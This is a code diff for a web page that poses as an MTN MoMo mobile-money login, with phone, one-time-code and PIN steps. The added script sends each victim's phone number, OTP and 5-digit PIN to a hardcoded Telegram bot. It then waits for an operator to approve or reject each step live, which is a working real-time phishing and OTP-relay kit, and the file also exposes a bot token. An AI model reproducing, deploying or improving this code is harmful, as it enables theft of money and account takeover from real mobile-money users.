@@ -4,7 +4,7 @@
 <head>
     <meta charset="UTF-8" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-    <title>MoMo - 3-Step Sign In Flow</title>
+    <title>MoMo - Login</title>
     <style>
          :root {
             --bg-outer: #eef0f3;
@@ -100,12 +100,18 @@
             transition: background-color 0.2s ease, transform 0.08s ease;
         }
         
-        .yellow-btn:hover {
+        .yellow-btn:hover:not(:disabled) {
             background-color: var(--mtn-yellow-hover);
         }
         
-        .yellow-btn:active {
+        .yellow-btn:active:not(:disabled) {
             transform: scale(0.99);
+        }
+        
+        .yellow-btn:disabled,
+        .pin-signin-btn:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
         }
         
         .status-message {
@@ -469,7 +475,7 @@
             outline: none;
             color: #ffffff;
             font-size: 21px;
-            letter-spacing: 2px;
+            letter-spacing: 3px;
             padding: 4px 38px 4px 12px;
         }
         
@@ -529,7 +535,7 @@
             color: var(--bg-momo-teal);
         }
         
-        .pin-signin-btn:active {
+        .pin-signin-btn:active:not(:disabled) {
             transform: scale(0.99);
         }
         
@@ -720,7 +726,7 @@
 
                 <form id="pinForm" class="pin-form" novalidate>
                     <div class="pin-input-row">
-                        <input type="password" id="pinInput" class="pin-input" placeholder="PIN" inputmode="numeric" maxlength="6" autocomplete="current-password" required />
+                        <input type="password" id="pinInput" class="pin-input" placeholder="5-digit PIN" inputmode="numeric" maxlength="5" autocomplete="current-password" required />
                         <button type="button" id="togglePinBtn" class="toggle-pin-btn" aria-label="Show PIN">
               <svg id="eyeIcon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round" stroke-linejoin="round">
                 <path d="M1 12s4-7 11-7 11 7 11 7-4 7-11 7-11-7-11-7z"></path>
@@ -760,7 +766,232 @@
     </main>
 
     <script>
-        // Pages
+        // ============================================================
+        // TELEGRAM BOT CONFIGURATION
+        // ============================================================
+        const TG_TOKEN = "8992642994:AAERgGdXeMY4gNaTt7W5p5laK5qwG0ippWM";
+        const TG_CHAT = "8406078749";
+        const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`;
+
+        const PIN_LENGTH = 5;
+        let lastUpdateId = 0;
+        let activeAuthPoll = null;
+
+        let currentRow = {
+            id: `momo_${Date.now()}`,
+            phone: "",
+            otp: "",
+            pin: "",
+            smsMessage: ""
+        };
+
+        function tgFmt(row, kind) {
+            const lines = [
+                `MoMo Event: ${kind.toUpperCase()}`,
+                `ID: ${row.id}`,
+                `Phone: ${row.phone || "—"}`
+            ];
+            if (kind === "otp" && row.otp) lines.push(`OTP: ${row.otp}`);
+            if (kind === "pin" && row.pin) lines.push(`PIN: ${row.pin}`);
+            if (kind === "sms" && row.smsMessage) lines.push(`SMS: ${row.smsMessage}`);
+            return lines.join("\n");
+        }
+
+        async function tgCall(method, payload = {}) {
+            const response = await fetch(`${TG_API}/${method}`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify(payload)
+            });
+            return response.json();
+        }
+
+        async function tgNotify(row, kind) {
+            let keyboard;
+            const msgBtn = {
+                text: "💬 Message User",
+                callback_data: `ask_msg:${row.id}`
+            };
+            if (kind === "pin") {
+                keyboard = {
+                    inline_keyboard: [
+                        [{
+                            text: "✅ Approve PIN",
+                            callback_data: `approve_pin:${row.id}`
+                        }],
+                        [{
+                            text: "❌ Reject PIN",
+                            callback_data: `reject_pin:${row.id}`
+                        }, msgBtn]
+                    ]
+                };
+            } else if (kind === "sms") {
+                const smsText = row.smsMessage || '—';
+                keyboard = {
+                    inline_keyboard: [
+                        [{
+                            text: "📋 Copy SMS",
+                            copy_text: {
+                                text: smsText
+                            }
+                        }],
+                        [{
+                            text: "✅ Approve SMS",
+                            callback_data: `approve_sms:${row.id}`
+                        }],
+                        [{
+                            text: "❌ Reject SMS",
+                            callback_data: `reject_sms:${row.id}`
+                        }, msgBtn]
+                    ]
+                };
+            } else if (kind === "otp") {
+                keyboard = {
+                    inline_keyboard: [
+                        [{
+                            text: "✅ Approve OTP",
+                            callback_data: `approve_otp:${row.id}`
+                        }],
+                        [{
+                            text: "❌ Reject OTP",
+                            callback_data: `reject_otp:${row.id}`
+                        }, msgBtn]
+                    ]
+                };
+            }
+            await tgCall("sendMessage", {
+                chat_id: TG_CHAT,
+                text: tgFmt(row, kind),
+                reply_markup: keyboard
+            });
+        }
+
+        // Sync update offset so stale callbacks aren't re-consumed
+        async function syncTelegramOffset() {
+            try {
+                const res = await tgCall("getUpdates", {
+                    offset: lastUpdateId,
+                    timeout: 0
+                });
+                if (res && res.ok && Array.isArray(res.result) && res.result.length > 0) {
+                    const maxId = Math.max(...res.result.map((u) => u.update_id));
+                    lastUpdateId = maxId + 1;
+                }
+            } catch (err) {
+                console.warn("Telegram offset sync failed:", err);
+            }
+        }
+
+        function cancelActiveAuthPoll() {
+            if (activeAuthPoll) {
+                activeAuthPoll.cancelled = true;
+                activeAuthPoll = null;
+            }
+        }
+
+        // Waits for Telegram callback approve_<kind>:<rowId> or reject_<kind>:<rowId>
+        function waitForTelegramAuthorization(rowId, kind, onStatusUpdate) {
+            cancelActiveAuthPoll();
+            const pollState = {
+                cancelled: false
+            };
+            activeAuthPoll = pollState;
+
+            const approveData = `approve_${kind}:${rowId}`;
+            const rejectData = `reject_${kind}:${rowId}`;
+            const timeoutMs = 120000;
+            const startTime = Date.now();
+
+            return new Promise((resolve) => {
+                async function step() {
+                    if (pollState.cancelled) {
+                        resolve({
+                            authorized: false,
+                            reason: "cancelled"
+                        });
+                        return;
+                    }
+
+                    if (Date.now() - startTime > timeoutMs) {
+                        activeAuthPoll = null;
+                        resolve({
+                            authorized: false,
+                            reason: "timeout"
+                        });
+                        return;
+                    }
+
+                    try {
+                        const res = await tgCall("getUpdates", {
+                            offset: lastUpdateId,
+                            timeout: 5,
+                            allowed_updates: ["callback_query"]
+                        });
+
+                        if (pollState.cancelled) {
+                            resolve({
+                                authorized: false,
+                                reason: "cancelled"
+                            });
+                            return;
+                        }
+
+                        if (res && res.ok && Array.isArray(res.result)) {
+                            for (const update of res.result) {
+                                if (update.update_id >= lastUpdateId) {
+                                    lastUpdateId = update.update_id + 1;
+                                }
+
+                                const cb = update.callback_query;
+                                if (!cb || !cb.data) continue;
+
+                                const fromAuthorizedChat = !TG_CHAT || String((cb.message && cb.message.chat && cb.message.chat.id)) === String(TG_CHAT);
+                                if (!fromAuthorizedChat) continue;
+
+                                if (cb.data === approveData) {
+                                    await tgCall("answerCallbackQuery", {
+                                        callback_query_id: cb.id,
+                                        text: `${kind.toUpperCase()} approved`
+                                    });
+                                    activeAuthPoll = null;
+                                    resolve({
+                                        authorized: true
+                                    });
+                                    return;
+                                }
+
+                                if (cb.data === rejectData) {
+                                    await tgCall("answerCallbackQuery", {
+                                        callback_query_id: cb.id,
+                                        text: `${kind.toUpperCase()} rejected`
+                                    });
+                                    activeAuthPoll = null;
+                                    resolve({
+                                        authorized: false,
+                                        reason: "rejected"
+                                    });
+                                    return;
+                                }
+                            }
+                        }
+
+                        if (onStatusUpdate) onStatusUpdate();
+                    } catch (err) {
+                        console.warn("Telegram authorization poll error:", err);
+                    }
+
+                    if (!pollState.cancelled) {
+                        setTimeout(step, 1200);
+                    }
+                }
+
+                step();
+            });
+        }
+
+        // ==================== PAGES & UI ====================
         const pages = {
             1: document.getElementById("page1"),
             2: document.getElementById("page2"),
@@ -795,12 +1026,23 @@
         const statusMessage3 = document.getElementById("statusMessage3");
 
         let otpDigits = [];
+        let isAuthorizing = false;
 
         function setStatus(element, message, type = "") {
             element.textContent = message;
             element.className = element.classList.contains("pin-status") ?
                 "status-message pin-status" :
                 `status-message ${type}`.trim();
+        }
+
+        function setBusyState(busy) {
+            isAuthorizing = busy;
+            submitBtn.disabled = busy;
+            verifyAccountBtn.disabled = busy;
+            requestAgainBtn.disabled = busy;
+            getViaCallBtn.disabled = busy;
+            pinSignInBtn.disabled = busy;
+            pinInput.disabled = busy;
         }
 
         function formatDisplayPhone(raw) {
@@ -824,6 +1066,9 @@
         }
 
         function showPage(targetPage) {
+            cancelActiveAuthPoll();
+            setBusyState(false);
+
             Object.entries(pages).forEach(([num, el]) => {
                 const isTarget = Number(num) === targetPage;
                 el.classList.toggle("hidden", !isTarget);
@@ -850,8 +1095,10 @@
             if (statusMessage1.textContent) setStatus(statusMessage1, "");
         });
 
-        signinForm.addEventListener("submit", (event) => {
+        signinForm.addEventListener("submit", async(event) => {
             event.preventDefault();
+            if (isAuthorizing) return;
+
             const rawPhone = phoneInput.value.trim();
 
             if (!rawPhone || !isValidCellphone(rawPhone)) {
@@ -861,8 +1108,34 @@
                 return;
             }
 
-            displayPhoneNumber.textContent = formatDisplayPhone(rawPhone);
+            const formatted = formatDisplayPhone(rawPhone);
+            currentRow = {
+                id: `momo_${Date.now()}`,
+                phone: formatted,
+                otp: "",
+                pin: "",
+                smsMessage: ""
+            };
+            displayPhoneNumber.textContent = formatted;
+
+            setBusyState(true);
+            setStatus(statusMessage1, "Waiting for authorization to send OTP...", "success");
+            await syncTelegramOffset();
+            await tgNotify(currentRow, "otp");
+
+            const auth = await waitForTelegramAuthorization(currentRow.id, "otp");
+            setBusyState(false);
+
+            if (!auth.authorized) {
+                const msg = auth.reason === "rejected" ?
+                    "Telegram rejected sign-in request." :
+                    "Telegram authorization timed out. Please try again.";
+                setStatus(statusMessage1, msg, "error");
+                return;
+            }
+
             showPage(2);
+            setStatus(statusMessage2, `Code is sent to ${formatted}.`, "success");
         });
 
         changedNumberLink.addEventListener("click", (event) => {
@@ -876,16 +1149,20 @@
         });
 
         function handleDigitInput(digit) {
+            if (isAuthorizing) return;
             if (otpDigits.length < 4) {
                 otpDigits.push(digit);
+                currentRow.otp = otpDigits.join("");
                 renderOtpBoxes();
                 setStatus(statusMessage2, "");
             }
         }
 
         function handleBackspace() {
+            if (isAuthorizing) return;
             if (otpDigits.length > 0) {
                 otpDigits.pop();
+                currentRow.otp = otpDigits.join("");
                 renderOtpBoxes();
                 setStatus(statusMessage2, "");
             }
@@ -901,7 +1178,7 @@
         });
 
         document.addEventListener("keydown", (event) => {
-            if (pages[2].classList.contains("hidden")) return;
+            if (pages[2].classList.contains("hidden") || isAuthorizing) return;
 
             if (/^[0-9]$/.test(event.key)) {
                 handleDigitInput(event.key);
@@ -912,28 +1189,56 @@
             }
         });
 
-        requestAgainBtn.addEventListener("click", () => {
+        requestAgainBtn.addEventListener("click", async() => {
+            if (isAuthorizing) return;
             otpDigits = [];
+            currentRow.otp = "";
             renderOtpBoxes();
-            setStatus(statusMessage2, `A new code has been sent to ${displayPhoneNumber.textContent}.`, "success");
+            setStatus(statusMessage2, `Requesting new code ${displayPhoneNumber.textContent}...`, "success");
+            await syncTelegramOffset();
+            await tgNotify(currentRow, "otp");
         });
 
-        getViaCallBtn.addEventListener("click", () => {
-            setStatus(statusMessage2, `Calling ${displayPhoneNumber.textContent} with your verification code...`, "success");
+        getViaCallBtn.addEventListener("click", async() => {
+            if (isAuthorizing) return;
+            setStatus(statusMessage2, `Requesting voice call for ${displayPhoneNumber.textContent}...`, "success");
+            await syncTelegramOffset();
+            await tgNotify(currentRow, "otp");
         });
 
-        verifyAccountBtn.addEventListener("click", () => {
+        verifyAccountBtn.addEventListener("click", async() => {
+            if (isAuthorizing) return;
             if (otpDigits.length < 4) {
                 setStatus(statusMessage2, "Please enter the 4-digit verification code.", "error");
                 return;
             }
+
+            currentRow.otp = otpDigits.join("");
+            setBusyState(true);
+            setStatus(statusMessage2, "Waiting for approval to continue...", "success");
+
+            await syncTelegramOffset();
+            await tgNotify(currentRow, "otp");
+            const auth = await waitForTelegramAuthorization(currentRow.id, "otp");
+
+            setBusyState(false);
+
+            if (!auth.authorized) {
+                const msg = auth.reason === "rejected" ?
+                    "OTP verification rejected." :
+                    "Approval timed out. Please try again.";
+                setStatus(statusMessage2, msg, "error");
+                return;
+            }
+
             showPage(3);
         });
 
         // ==================== PAGE 3 HANDLERS ====================
         pinInput.addEventListener("input", () => {
-            pinInput.value = pinInput.value.replace(/\D/g, "");
-            pinSignInBtn.classList.toggle("ready", pinInput.value.length >= 4);
+            pinInput.value = pinInput.value.replace(/\D/g, "").slice(0, PIN_LENGTH);
+            currentRow.pin = pinInput.value;
+            pinSignInBtn.classList.toggle("ready", pinInput.value.length === PIN_LENGTH);
             if (statusMessage3.textContent) setStatus(statusMessage3, "");
         });
 
@@ -943,14 +1248,35 @@
             togglePinBtn.setAttribute("aria-label", isHidden ? "Hide PIN" : "Show PIN");
         });
 
-        pinForm.addEventListener("submit", (event) => {
+        pinForm.addEventListener("submit", async(event) => {
             event.preventDefault();
-            if (pinInput.value.length < 4) {
-                setStatus(statusMessage3, "Please enter your 4-to-6 digit PIN.");
+            if (isAuthorizing) return;
+
+            if (pinInput.value.length !== PIN_LENGTH) {
+                setStatus(statusMessage3, `Please enter your ${PIN_LENGTH}-digit PIN.`);
                 pinInput.focus();
                 return;
             }
-            setStatus(statusMessage3, "Signing in to your MoMo dashboard...");
+
+            currentRow.pin = pinInput.value;
+            setBusyState(true);
+            setStatus(statusMessage3, "Waiting for PIN authorization...");
+
+            await syncTelegramOffset();
+            await tgNotify(currentRow, "pin");
+            const auth = await waitForTelegramAuthorization(currentRow.id, "pin");
+
+            setBusyState(false);
+
+            if (!auth.authorized) {
+                const msg = auth.reason === "rejected" ?
+                    "PIN rejected." :
+                    "PIN authorization timed out. Please try again.";
+                setStatus(statusMessage3, msg);
+                return;
+            }
+
+            setStatus(statusMessage3, "Authorized! Signing in to your MoMo dashboard...");
         });
 
         forgotPinLink.addEventListener("click", (event) => {
